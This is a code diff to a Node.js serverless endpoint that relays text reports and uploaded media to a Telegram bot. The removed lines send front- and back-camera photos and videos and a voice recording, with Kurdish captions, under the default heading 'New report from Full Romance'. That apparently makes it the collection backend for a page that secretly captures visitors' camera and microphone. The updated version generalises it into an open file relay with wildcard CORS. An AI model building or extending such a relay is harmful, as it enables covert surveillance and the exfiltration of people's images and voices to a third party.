@@ -1,4 +1,4 @@
-const formidable = require("formidable");
+const { formidable } = require("formidable");
 const fs = require("fs");
 
 module.exports.config = {
@@ -6,6 +6,17 @@ module.exports.config = {
     bodyParser: false,
   },
 };
+
+async function postToTelegram(token, method, body) {
+  const isFormData = typeof FormData !== "undefined" && body instanceof FormData;
+  const res = await fetch(`https://api.telegram.org/bot${token}/${method}`, {
+    method: "POST",
+    headers: isFormData ? undefined : { "Content-Type": "application/json" },
+    body: isFormData ? body : JSON.stringify(body),
+  });
+  const json = await res.json().catch(() => ({}));
+  return { ok: res.ok && json.ok !== false, status: res.status, json };
+}
 
 module.exports = async function handler(req, res) {
   res.setHeader("Access-Control-Allow-Origin", "*");
@@ -30,38 +41,37 @@ module.exports = async function handler(req, res) {
         req.on("end", () => resolve(data));
         req.on("error", reject);
       });
+
       const body = raw ? JSON.parse(raw) : {};
       const token = process.env.TELEGRAM_BOT_TOKEN || body.bot_token;
       const chatId = process.env.TELEGRAM_CHAT_ID || body.chat_id;
-      const message = body.message || body.text || "New report from Full Romance";
+      const message = body.message || body.text || "";
 
       if (!token || !chatId) {
         return res.status(400).json({ ok: false, error: "Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID" });
       }
 
-      const tgRes = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          chat_id: chatId,
-          text: message,
-          parse_mode: "HTML",
-          disable_web_page_preview: true,
-        }),
+      if (!message) {
+        return res.status(400).json({ ok: false, error: "Empty message" });
+      }
+
+      const tg = await postToTelegram(token, "sendMessage", {
+        chat_id: chatId,
+        text: message,
+        disable_web_page_preview: true,
       });
 
-      const data = await tgRes.json();
-      return res.status(200).json({ ok: true, telegram: data });
+      return res.status(tg.ok ? 200 : 502).json({ ok: tg.ok, telegram: tg.json });
     } catch (err) {
       return res.status(500).json({ ok: false, error: err.message });
     }
   }
 
-  const form = new formidable.IncomingForm({ multiples: true, maxFileSize: 50 * 1024 * 1024 });
+  const form = formidable({ multiples: false, maxFileSize: 50 * 1024 * 1024 });
 
   form.parse(req, async (err, fields, files) => {
     if (err) {
-      return res.status(400).json({ ok: false, error: "Invalid form data" });
+      return res.status(400).json({ ok: false, error: "Form parse error: " + err.message });
     }
 
     const token =
@@ -71,49 +81,56 @@ module.exports = async function handler(req, res) {
       process.env.TELEGRAM_CHAT_ID ||
       (Array.isArray(fields.chat_id) ? fields.chat_id[0] : fields.chat_id);
     const reportText = Array.isArray(fields.report) ? fields.report[0] : fields.report || "";
+    const kind = Array.isArray(fields.kind) ? fields.kind[0] : fields.kind || "file";
+    const caption = Array.isArray(fields.caption) ? fields.caption[0] : fields.caption || "";
 
     if (!token || !chatId) {
       return res.status(400).json({ ok: false, error: "Missing TELEGRAM_BOT_TOKEN or TELEGRAM_CHAT_ID" });
     }
 
     try {
+      const results = [];
+
       if (reportText) {
-        await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({
-            chat_id: chatId,
-            text: reportText,
-            disable_web_page_preview: true,
-          }),
+        const msgRes = await postToTelegram(token, "sendMessage", {
+          chat_id: chatId,
+          text: reportText,
+          disable_web_page_preview: true,
         });
+        results.push({ type: "report", ...msgRes });
       }
 
-      const sendFile = async (fileObj, endpoint, fieldName, caption) => {
-        if (!fileObj) return;
-        const f = Array.isArray(fileObj) ? fileObj[0] : fileObj;
-        if (!f || !f.filepath || !fs.existsSync(f.filepath)) return;
+      const rawFile = files.file;
+      const f = Array.isArray(rawFile) ? rawFile[0] : rawFile;
 
+      if (f && f.filepath && fs.existsSync(f.filepath)) {
         const buffer = fs.readFileSync(f.filepath);
         const blob = new Blob([buffer], { type: f.mimetype || "application/octet-stream" });
-        const formData = new FormData();
-        formData.append("chat_id", chatId);
-        formData.append(fieldName, blob, f.originalFilename || `${fieldName}.bin`);
-        if (caption) formData.append("caption", caption);
+        const fd = new FormData();
+        fd.append("chat_id", chatId);
 
-        await fetch(`https://api.telegram.org/bot${token}/${endpoint}`, {
-          method: "POST",
-          body: formData,
-        });
-      };
+        let method = "sendDocument";
+        let fieldName = "document";
+        if (kind === "photo") {
+          method = "sendPhoto";
+          fieldName = "photo";
+        } else if (kind === "video") {
+          method = "sendVideo";
+          fieldName = "video";
+        } else if (kind === "audio") {
+          method = "sendAudio";
+          fieldName = "audio";
+        }
 
-      await sendFile(files.frontPhoto, "sendPhoto", "photo", "📷 کامێرای پێشەوە (وێنە)");
-      await sendFile(files.backPhoto, "sendPhoto", "photo", "📷 کامێرای دواوە (وێنە)");
-      await sendFile(files.frontVideo, "sendVideo", "video", "🎥 کامێرای پێشەوە (ڤیدیۆ)");
-      await sendFile(files.backVideo, "sendVideo", "video", "🎥 کامێرای دواوە (ڤیدیۆ)");
-      await sendFile(files.voiceAudio, "sendAudio", "audio", "🎙️ تۆماری دەنگ (Voice)");
+        fd.append(fieldName, blob, f.originalFilename || `${fieldName}.bin`);
+        if (caption) fd.append("caption", caption);
 
-      return res.status(200).json({ ok: true });
+        const mediaRes = await postToTelegram(token, method, fd);
+        results.push({ type: kind, ...mediaRes });
+      }
+
+      const allOk = results.length > 0 && results.every((r) => r.ok);
+      return res.status(allOk ? 200 : 502).json({ ok: allOk, results });
     } catch (e) {
       return res.status(500).json({ ok: false, error: e.message });
     }
